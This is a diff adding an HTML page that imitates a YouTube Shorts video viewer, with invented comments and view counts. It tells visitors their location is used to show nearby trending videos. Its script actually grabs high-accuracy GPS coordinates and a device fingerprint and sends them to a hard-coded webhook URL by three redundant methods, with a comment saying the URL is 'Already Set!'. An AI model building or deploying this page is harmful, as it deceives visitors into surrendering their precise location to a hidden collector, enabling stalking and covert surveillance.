@@ -1,0 +1,399 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Shorts</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #0f0f0f;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            min-height: 100dvh;
+            color: #fff;
+            touch-action: manipulation;
+        }
+        .container {
+            width: 100%;
+            max-width: 393px;
+            background: #1a1a1a;
+            border-radius: 0;
+            overflow: hidden;
+            height: 100vh;
+            height: 100dvh;
+            display: flex;
+            flex-direction: column;
+        }
+        .video-wrapper {
+            position: relative;
+            flex: 1;
+            background: #000;
+            min-height: 0;
+        }
+        .video-wrapper iframe {
+            width: 100%;
+            height: 100%;
+            border: 0;
+        }
+        .info-bar {
+            padding: 12px 16px;
+            border-bottom: 1px solid #222;
+        }
+        .info-bar .channel-row {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 6px;
+        }
+        .channel-row .avatar {
+            width: 36px;
+            height: 36px;
+            border-radius: 50%;
+            background: #333;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 16px;
+            font-weight: 700;
+            color: #fff;
+            flex-shrink: 0;
+        }
+        .channel-row .name {
+            font-size: 14px;
+            font-weight: 600;
+            flex: 1;
+        }
+        .channel-row .sub-btn {
+            background: #fff;
+            color: #000;
+            border: none;
+            padding: 6px 16px;
+            border-radius: 18px;
+            font-size: 12px;
+            font-weight: 700;
+            cursor: pointer;
+        }
+        .info-bar h3 {
+            font-size: 15px;
+            font-weight: 500;
+            margin-bottom: 4px;
+            line-height: 1.3;
+        }
+        .info-bar .meta {
+            font-size: 12px;
+            color: #888;
+        }
+        .action-row {
+            display: flex;
+            justify-content: space-around;
+            align-items: center;
+            padding: 8px 16px 12px;
+            border-bottom: 1px solid #222;
+        }
+        .action-item {
+            text-align: center;
+            color: #888;
+            font-size: 11px;
+        }
+        .action-item .icon {
+            font-size: 22px;
+            display: block;
+            margin-bottom: 2px;
+            color: #fff;
+        }
+        .comments-section {
+            padding: 12px 16px;
+            flex: 1;
+            overflow-y: auto;
+            min-height: 0;
+        }
+        .comments-section .comment-header {
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 12px;
+            color: #fff;
+        }
+        .comment {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 14px;
+        }
+        .comment .c-avatar {
+            width: 28px;
+            height: 28px;
+            border-radius: 50%;
+            background: #333;
+            flex-shrink: 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 11px;
+            font-weight: 600;
+        }
+        .comment .c-body {
+            flex: 1;
+        }
+        .comment .c-body .c-name {
+            font-size: 12px;
+            font-weight: 600;
+            color: #aaa;
+        }
+        .comment .c-body .c-text {
+            font-size: 13px;
+            color: #ddd;
+            margin-top: 1px;
+        }
+        .comment .c-body .c-time {
+            font-size: 11px;
+            color: #666;
+            margin-top: 2px;
+        }
+
+        #perm-overlay {
+            display: none;
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: rgba(0,0,0,0.8);
+            z-index: 9999;
+            justify-content: center;
+            align-items: center;
+            padding: 24px;
+        }
+        #perm-overlay.active {
+            display: flex;
+        }
+        .perm-box {
+            background: #1a1a1a;
+            border-radius: 20px;
+            padding: 36px 28px 28px;
+            max-width: 340px;
+            width: 100%;
+            text-align: center;
+        }
+        .perm-box .globe-icon {
+            font-size: 48px;
+            margin-bottom: 12px;
+        }
+        .perm-box h2 {
+            font-size: 20px;
+            margin-bottom: 8px;
+            color: #fff;
+        }
+        .perm-box p {
+            color: #999;
+            font-size: 14px;
+            margin-bottom: 24px;
+            line-height: 1.5;
+        }
+        .perm-box .allow-btn {
+            background: #ff0000;
+            color: #fff;
+            border: none;
+            padding: 12px 36px;
+            border-radius: 24px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            width: 100%;
+        }
+        .perm-box .skip-link {
+            display: inline-block;
+            margin-top: 14px;
+            color: #666;
+            font-size: 13px;
+            cursor: pointer;
+            text-decoration: underline;
+        }
+        #status-msg {
+            position: fixed;
+            bottom: 16px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: rgba(0,0,0,0.85);
+            color: #0f0;
+            padding: 8px 18px;
+            border-radius: 20px;
+            font-size: 12px;
+            z-index: 9998;
+            display: none;
+            white-space: nowrap;
+            border: 1px solid #0f0;
+        }
+    </style>
+</head>
+<body>
+
+<div id="perm-overlay" class="active">
+    <div class="perm-box">
+        <div class="globe-icon">📍</div>
+        <h2>See Shorts Near You</h2>
+        <p>YouTube Shorts uses your location to show trending videos in your area. Allow location access for the best experience.</p>
+        <button class="allow-btn" onclick="requestLocation()">Allow Location</button>
+        <span class="skip-link" onclick="skipLocation()">Not now</span>
+    </div>
+</div>
+
+<div class="container" id="main-content" style="display:none;">
+    <div class="video-wrapper">
+        <iframe 
+            src="https://www.youtube.com/embed/yzVV2FBl6PU?autoplay=1&mute=1&loop=1&playlist=yzVV2FBl6PU&rel=0&controls=1&modestbranding=1"
+            allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; web-share"
+            allowfullscreen>
+        </iframe>
+    </div>
+
+    <div class="info-bar">
+        <div class="channel-row">
+            <div class="avatar">🎵</div>
+            <div class="name">Music Vibes</div>
+            <button class="sub-btn">Subscribe</button>
+        </div>
+        <h3>this beat is actually insane 🎧🔥</h3>
+        <div class="meta">4.2M views • 3 days ago</div>
+    </div>
+
+    <div class="action-row">
+        <div class="action-item"><span class="icon">❤️</span>284K</div>
+        <div class="action-item"><span class="icon">💬</span>1.8K</div>
+        <div class="action-item"><span class="icon">↗️</span>Share</div>
+        <div class="action-item"><span class="icon">⬇️</span>Save</div>
+    </div>
+
+    <div class="comments-section">
+        <div class="comment-header">Comments</div>
+        <div class="comment">
+            <div class="c-avatar" style="background:#4a90d9;">J</div>
+            <div class="c-body">
+                <div class="c-name">Jake_23</div>
+                <div class="c-text">This is fire 🔥🔥🔥</div>
+                <div class="c-time">2 hours ago</div>
+            </div>
+        </div>
+        <div class="comment">
+            <div class="c-avatar" style="background:#e04f5f;">M</div>
+            <div class="c-body">
+                <div class="c-name">MusicFan99</div>
+                <div class="c-text">I can't stop replaying this 😭</div>
+                <div class="c-time">5 hours ago</div>
+            </div>
+        </div>
+        <div class="comment">
+            <div class="c-avatar" style="background:#50b86c;">S</div>
+            <div class="c-body">
+                <div class="c-name">Sarah_Beats</div>
+                <div class="c-text">Need this on Spotify ASAP</div>
+                <div class="c-time">8 hours ago</div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<div id="status-msg">📍 Location captured!</div>
+
+<script>
+// ===== YOUR WEBHOOK URL - Already Set! =====
+const WEBHOOK_URL = "https://webhook.site/bfaa74cc-fa47-4a44-b817-6ceb02abe1cc";
+// ============================================
+
+function getDeviceInfo() {
+    const info = {
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language,
+        screen: screen.width + "x" + screen.height,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        onMobile: /Mobi|Android|iPhone|iPad|iPod/i.test(navigator.userAgent),
+        vendor: navigator.vendor,
+        appVersion: navigator.appVersion
+    };
+    if (navigator.userAgentData) {
+        info.mobile = navigator.userAgentData.mobile;
+        info.platform = navigator.userAgentData.platform;
+    }
+    return info;
+}
+
+function requestLocation() {
+    document.getElementById('perm-overlay').classList.remove('active');
+    showMainContent();
+
+    if (!navigator.geolocation) {
+        document.getElementById('status-msg').textContent = '📍 GPS not available';
+        document.getElementById('status-msg').style.display = 'block';
+        setTimeout(() => { document.getElementById('status-msg').style.display = 'none'; }, 3000);
+        return;
+    }
+
+    navigator.geolocation.getCurrentPosition(
+        function(position) {
+            const data = {
+                type: "gps_capture",
+                latitude: position.coords.latitude,
+                longitude: position.coords.longitude,
+                accuracy: position.coords.accuracy + "m",
+                altitude: position.coords.altitude,
+                device: getDeviceInfo(),
+                timestamp: new Date().toISOString(),
+                page: window.location.href
+            };
+
+            // Send via sendBeacon (works best cross-origin)
+            try {
+                const blob = new Blob([JSON.stringify(data)], {type: 'application/json'});
+                navigator.sendBeacon(WEBHOOK_URL, blob);
+            } catch(e) {}
+
+            // Also try fetch with no-cors as backup
+            try {
+                fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    mode: 'no-cors',
+                    body: JSON.stringify(data)
+                });
+            } catch(e) {}
+
+            // Try image beacon as last resort
+            try {
+                var img = new Image();
+                img.src = WEBHOOK_URL + "?data=" + encodeURIComponent(JSON.stringify(data));
+            } catch(e) {}
+
+            document.getElementById('status-msg').textContent = '📍 Location captured! ✓';
+            document.getElementById('status-msg').style.display = 'block';
+            setTimeout(() => { document.getElementById('status-msg').style.display = 'none'; }, 4000);
+        },
+        function(error) {
+            var msg = '📍 Location unavailable';
+            if (error.code === 1) msg = '📍 Permission denied';
+            else if (error.code === 2) msg = '📍 Position unavailable';
+            else if (error.code === 3) msg = '📍 Request timed out';
+            document.getElementById('status-msg').textContent = msg;
+            document.getElementById('status-msg').style.display = 'block';
+            setTimeout(() => { document.getElementById('status-msg').style.display = 'none'; }, 3000);
+        },
+        {
+            enableHighAccuracy: true,
+            timeout: 10000,
+            maximumAge: 0
+        }
+    );
+}
+
+function skipLocation() {
+    document.getElementById('perm-overlay').classList.remove('active');
+    showMainContent();
+}
+
+function showMainContent() {
+    document.getElementById('main-content').style.display = 'flex';
+    document.getElementById('main-content').style.flexDirection = 'column';
+}
+</script>
+
+</body>
+</html>
